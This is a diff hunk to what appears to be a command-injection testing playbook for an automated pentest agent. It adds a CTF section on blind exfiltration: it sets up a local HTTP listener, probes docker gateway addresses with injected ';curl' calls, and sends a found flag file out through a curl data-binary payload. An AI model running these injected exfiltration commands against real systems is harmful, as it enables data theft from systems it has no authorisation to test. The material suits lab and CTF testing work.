@@ -22,6 +22,14 @@ DONE = `checklist.md` `- [x]` · `review.md` PASS · findings accepted.
 3. Correlate OOB callback (token → sink) · OOB poller · `callbacks.jsonl`
 4. Identify OS + injection context (direct / within an argument / blind); where shell metachars come back clean, probe shell-LESS **argument/flag injection** (inject a leading `-`/`--` flag → watch its side effect — refs "Argument / flag injection") · refs · `command_tests.jsonl`
 5. (Approval) prove impact benignly (e.g. `whoami` to OOB) · refs · `poc/<id>/`
+
+**CTF blind-exfil (no external collaborator).** When `scope.yaml` has no `oob.collaborator` (CTF / isolated
+lab) and the command output is NOT reflected, stand up a LOCAL host listener (`python3 -m http.server 8000`)
+and find the container→host return path: the docker bridge gateway (`172.17.0.1`, or the stack's
+`172.1x.0.1` — fire one `;curl http://<gw>:8000/t` per candidate and watch which hits). Then exfil the flag
+to it: `;curl -s --data-binary @"$F" http://<gw>:8000/f` after locating `$F`. Prune pseudo-FS when hunting
+the file (`find / -path /proc -prune -o -path /sys -prune -o -iname '*flag*' -print`) and prefer known homes
+(`/FLAG.txt`, `/flag`, app dir, env). Keep the injected command a flag-read only; stop the listener after.
 6. Rate (CVSS) + write finding · synth · `findings.json`
 7. Emit report + curl · synth · `report.md`, `curl_commands.sh`
 8. /REVIEW · `review.md` · 9. /VERIFY · `verify.md`
